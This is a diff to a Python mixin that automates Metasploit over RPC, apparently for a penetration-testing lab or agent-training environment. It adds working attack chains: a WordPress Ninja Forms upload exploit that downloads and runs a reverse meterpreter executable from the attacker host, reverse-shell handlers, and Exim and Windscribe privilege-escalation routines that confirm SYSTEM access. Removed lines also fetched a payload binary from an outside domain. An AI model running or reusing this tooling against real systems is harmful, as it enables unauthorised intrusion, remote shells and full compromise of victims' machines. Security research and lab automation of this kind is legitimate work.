@@ -8,6 +8,9 @@ and ``logger`` the stubs below declare for the type checker.
 
 import re
 import time
+
+from collections.abc import Callable, Iterator
+from contextlib import contextmanager
 from typing import TYPE_CHECKING, Any
 
 
@@ -22,6 +25,7 @@ class MsfModuleMixin:
 
         logger: logging.Logger
         lhost: str
+        client: Any
 
         def run_module(self, module_type: str, module_name: str, module_params: dict[str, Any], payload_name: str | None = None, payload_params: dict[str, Any] | None = None, forced_params: dict[str, Any] | None = None, run_with_console: bool = True, verbose: bool = False) -> Any: ...
         def get_session_id(self, result: str, rhost: str) -> str | None: ...
@@ -52,26 +56,96 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def exploit_wp_ninja_forms_unauthenticated_file_upload(self, rhost: str) -> str | None:
-        result = self.run_module(
-                module_type = 'exploit',
-                module_name = 'multi/http/wp_ninja_forms_unauthenticated_file_upload',
-                module_params = {'RHOSTS': rhost, 'TARGETURI': '/wordpress/', 'FORM_PATH': 'index.php/king-of-hearts/', 'RPORT': '80', 'AllowNoCleanup': True},
-                payload_name = 'php/download_exec',
-                payload_params = {'URL': 'http://joo5dahp.wz.cz/7FxWg5fH.exe'}
-                # this binary was generated with `msfvenom -p windows/meterpreter/bind_tcp  -f exe -o 7FxWg5fH.exe`
-        )
+        sessions_before = set(self.get_sessions().keys())
+        with self._handler_jobs_cleanup():
+            handler = self.client.modules.use('exploit', 'multi/handler')
+            payload = self.client.modules.use('payload', 'windows/x64/meterpreter_reverse_tcp')
+            payload['LHOST'] = self.lhost
+            payload['LPORT'] = 4444
+            handler.execute(payload=payload)
 
-        # start the handler
-        result = self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'multi/handler',
-                        module_params = {},
-                        payload_name = 'windows/meterpreter/bind_tcp',
-                        payload_params = {'RHOST': rhost, 'LPORT': 4444},
-                )
+            self.run_module(
+                    module_type = 'exploit',
+                    module_name = 'multi/http/wp_ninja_forms_unauthenticated_file_upload',
+                    module_params = {'RHOSTS': rhost, 'TARGETURI': '/wordpress/', 'FORM_PATH': 'index.php/king-of-hearts/', 'RPORT': '80', 'AllowNoCleanup': True},
+                    payload_name = 'php/download_exec',
+                    payload_params = {'URL': f'http://{self.lhost}:8000/windows_x64_reverse_meterpreter_4444.exe'},
+                    run_with_console = False,
+            )
 
-        return self.get_session_id(result, rhost)
+            confirmed, _ = self._wait_for_new_session(
+                sessions_before,
+                match=lambda s: s.get('session_host') == rhost or s.get('target_host') == rhost,
+            )
+            return confirmed
 
+    def _wait_for_new_session(
+        self,
+        sessions_before: set[str],
+        match: Callable[[dict[str, Any]], bool] | None = None,
+        confirm: Callable[[str], bool] | None = None,
+        attempts: int = 18,
+        delay: int = 5,
+    ) -> tuple[str | None, str | None]:
+        """Poll ``session.list`` for a session that opened after ``sessions_before``.
+
+        The Metasploit RPC API exposes no push or subscription for sessions
+        (``session.list`` is the only enumeration method and takes no change
+        cursor), so a session that arrives asynchronously at a background handler
+        can only be noticed by diffing the list on a timer. This is the shared
+        "fake callback" the reverse/handler-based exploits build on.
+
+        ``match`` filters the newly-seen sessions by their info dict (e.g. by host);
+        ``confirm`` is the authoritative per-session check (e.g. a ``whoami``). The
+        newest candidate that passes ``confirm`` is returned as the first element;
+        the newest ``match`` is returned as the second (a fallback for when the host
+        fields are blank right after an escalation but ``confirm`` never succeeds).
+        With no ``confirm`` the newest match is itself the confirmed result. Returns
+        ``(confirmed, fallback)`` and stops as soon as a confirmed session is found.
+        """
+        fallback: str | None = None
+        for _ in range(attempts):
+            time.sleep(delay)
+            sessions = self.get_sessions()
+            new_ids = set(sessions.keys()) - sessions_before
+            if match is not None:
+                matched = [s for s in new_ids if match(sessions.get(s, {}))]
+            else:
+                matched = list(new_ids)
+            if confirm is None:
+                if matched:
+                    newest = str(sorted(matched, key=int)[-1])
+                    return newest, newest
+                continue
+            if matched:
+                fallback = str(sorted(matched, key=int)[-1])
+            pool = matched or sorted(new_ids, key=int)
+            for cand in sorted(pool, key=int, reverse=True):
+                if confirm(cand):
+                    return str(cand), fallback
+        return None, fallback
+
+    @contextmanager
+    def _handler_jobs_cleanup(self) -> Iterator[None]:
+        """Stop any Metasploit jobs created within the ``with`` block on exit.
+
+        Reverse/bind handlers run as background jobs (configured explicitly on
+        ``multi/handler`` or spun up by a local exploit module). Diffing
+        ``jobs.list`` around the block and stopping only the jobs it added keeps
+        handlers from accumulating across episodes, without touching unrelated jobs
+        such as the payload-serving HTTP job or another host's handler. Stopping a
+        handler job tears down its listener but leaves the sessions it already
+        opened intact.
+        """
+        jobs_before = set(self.client.jobs.list.keys())
+        try:
+            yield
+        finally:
+            for jid in set(self.client.jobs.list.keys()) - jobs_before:
+                try:
+                    self.client.jobs.stop(jid)
+                except Exception:
+                    self.logger.debug('failed to stop handler job %s', jid, exc_info=True)
 
     def exploit_elasticsearch_script_mvel_rce(self, rhost: str) -> str | None:
         result = self.run_module(
@@ -100,55 +174,123 @@ class MsfModuleMixin:
         result = self.run_module(
                         module_type = 'exploit',
                         module_name = 'linux/local/overlayfs_priv_esc',
-                        module_params = {'SESSION': session_id, 'target': 0}, # TODO: target maybe needs to be a property
+                        module_params = {'SESSION': session_id, 'target': 0},
                         payload_name = 'linux/x86/shell/bind_tcp',
                         payload_params = {'RHOST': rhost, 'LPORT': 8181},
                 )
 
         return self.get_session_id(result, rhost)
 
-    def privesc_docker_daemon(self, rhost: str, session_id: Any) -> str | None:
+    def privesc_exim_deliver_message(self, rhost: str, session_id: Any) -> str | None:
+        if self.get_sessions().get(str(session_id), {}).get('type') != 'meterpreter':
+            session_id = self.post_shell_to_meterpreter(session_id)
+            if session_id is None:
+                return None
         result = self.run_module(
                         module_type = 'exploit',
-                        module_name = 'linux/local/docker_daemon_privilege_escalation',
-                        module_params = {'SESSION': session_id, 'AutoCheck': False, 'ForceExploit': True, 'WritableDir': '/tmp'},
-                        payload_name = 'linux/x64/shell/reverse_tcp',
-                        payload_params = {'LHOST': self.lhost, 'LPORT': 8181},
+                        module_name = 'linux/local/exim4_deliver_message_priv_esc',
+                        module_params = {'SESSION': int(session_id)},
+                        payload_name = 'linux/x64/meterpreter/reverse_tcp',
+                        payload_params = {'LHOST': self.lhost, 'LPORT': 4433, 'PrependSetuid': True},
                 )
 
         return self.get_session_id(result, rhost)
 
-    def privesc_service_permissions(self, rhost: str, session_id: Any) -> str | None:
-        result = self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'windows/local/service_permissions',
-                        module_params = {'SESSION': session_id, 'AGGRESSIVE': False},
-                        payload_name = 'windows/meterpreter/reverse_tcp',
-                        payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
+    def _session_is_system(self, session_id: Any) -> bool:
+        try:
+            whoami = self.run_shell_command(session_id, 'whoami', os='windows')
+        except Exception as exc:
+            self.logger.debug('pe_windscribe: whoami on session %s failed: %s', session_id, exc)
+            return False
+        return 'nt authority\\system' in whoami.lower()
+
+    def privesc_windscribe(self, rhost: str, session_id: Any) -> str | None:
+        before_sessions = self.get_sessions()
+        parent_host = before_sessions.get(str(session_id), {}).get('session_host')
+        target_hosts = {host for host in (rhost, parent_host) if host}
+        sessions_before = set(before_sessions.keys())
+
+        def on_target_host(info: dict[str, Any]) -> bool:
+            return (info.get('session_host') in target_hosts
+                    or info.get('target_host') in target_hosts)
+
+        confirmed: str | None = None
+        fallback: str | None = None
+        with self._handler_jobs_cleanup():
+            for attempt in range(4):
+                lport = 8182 + attempt
+                output = self.run_module(
+                                module_type = 'exploit',
+                                module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
+                                module_params = {'SESSION': session_id},
+                                payload_name = 'windows/meterpreter/reverse_tcp',
+                                payload_params = {'LHOST': self.lhost, 'LPORT': lport},
+                        )
+                if output:
+                    for line in output.splitlines():
+                        lowered = line.lower()
+                        if ('no session was created' in lowered
+                                or 'exploit aborted' in lowered
+                                or 'not be exploited' in lowered):
+                            self.logger.info('pe_windscribe (attempt %d/4): %s', attempt + 1, line.strip())
+
+                confirmed, attempt_fallback = self._wait_for_new_session(
+                    sessions_before,
+                    match=on_target_host,
+                    confirm=self._session_is_system,
+                    attempts=20,
+                    delay=3,
                 )
+                fallback = attempt_fallback or fallback
+                if confirmed:
+                    break
+                self.logger.info('pe_windscribe produced no confirmed SYSTEM session (attempt %d/4); retrying', attempt + 1)
 
-        return self.get_session_id(result, rhost)
+        if confirmed:
+            return confirmed
+        if fallback is not None:
+            self.logger.warning('pe_windscribe: returning session %s without SYSTEM confirmation', fallback)
+            return fallback
+        return None
 
-    def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
-        self.run_module(
-                        module_type = 'post',
-                        module_name = 'multi/manage/shell_to_meterpreter',
-                        module_params = {'SESSION': session_id, 'LPORT': 8181, 'HANDLER': False, 'PAYLOAD_OVERRIDE': 'linux/x86/meterpreter/bind_tcp'} # works only on linux machines
-                )
-
-        time.sleep(5)
-
-        # start the handler
+    def post_shell_to_meterpreter(self, session_id: Any, payload: str | None = None, lport: int = 4455, platform: str = 'linux') -> str | None:
         rhost = self.get_sessions()[str(session_id)]['target_host']
-        result = self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'multi/handler',
-                        module_params = {},
-                        payload_name = 'linux/x86/meterpreter/bind_tcp',
-                        payload_params = {'RHOST': rhost, 'LPORT': 8181},
-                )
+        sessions_before = set(self.get_sessions().keys())
+        is_bind = payload is not None and 'bind' in payload
 
-        return self.get_session_id(result, rhost)
+        params: dict[str, Any] = {'SESSION': session_id, 'LPORT': lport, 'HANDLER': not is_bind}
+        if payload is not None:
+            params['PAYLOAD_OVERRIDE'] = payload
+            params['PLATFORM_OVERRIDE'] = platform
+        if not is_bind:
+            params['LHOST'] = self.lhost
+
+        with self._handler_jobs_cleanup():
+            self.run_module(
+                            module_type = 'post',
+                            module_name = 'multi/manage/shell_to_meterpreter',
+                            module_params = params,
+                    )
+            if is_bind:
+                result = self.run_module(
+                                module_type = 'exploit',
+                                module_name = 'multi/handler',
+                                module_params = {},
+                                payload_name = payload,
+                                payload_params = {'RHOST': rhost, 'LPORT': lport},
+                        )
+                confirmed = self.get_session_id(result, rhost)
+                if confirmed is not None:
+                    return confirmed
+
+            confirmed, _ = self._wait_for_new_session(
+                sessions_before,
+                match=lambda s: s.get('type') == 'meterpreter'
+                        and (s.get('session_host') == rhost or s.get('target_host') == rhost),
+                attempts=18,
+                delay=5,
+            )
+            return confirmed
 
     def scan_portscan(self, rhosts: str, ports: str, threads: int = 10) -> list[str]:
         result = self.run_module(
@@ -171,7 +313,8 @@ class MsfModuleMixin:
                 module_params = {'RHOSTS': rhosts, 'RPORT': port, 'THREADS': threads, 'DICTIONARY': '/vagrant/http_dir.txt'},
                 run_with_console = True
         )
-        result = [line for line in result.split('\n') if '[+] Found' in line and ' 200 ' in line]
+        result = [line for line in result.split('\n')
+                  if '[+] Found' in line and re.search(r' (200|301|302|403) ', line)]
         print(result)
         result = [_group1(re.match(r".*https?://.+/(.+)/ [0-9]+ .*", x)) for x in result]
 
@@ -207,20 +350,6 @@ class MsfModuleMixin:
 
         self.logger.info(f"Scan result: {nresult}")
         return nresult
-
-    # def scan_os_nmap(self, rhost):
-    #       output = self.run_msf_command(f"sudo nmap -O {rhost}") # TODO use of proxychains ??
-
-    #       result = [line for line in output.split('\n') if line.startswith('Running:') ]
-    #       nresult = []
-    #       for line in result:
-    #               if "Windows" in line:
-    #                       nresult.append("windows")
-    #               elif "Linux" in line:
-    #                       nresult.append("linux")
-
-    #       self.logger.info(f"Scan result: {nresult}")
-    #       return nresult
 
     def get_os_by_cmd(self, session_id: Any) -> str | None:
         if "Linux" in self.run_shell_command(session_id, "uname"):
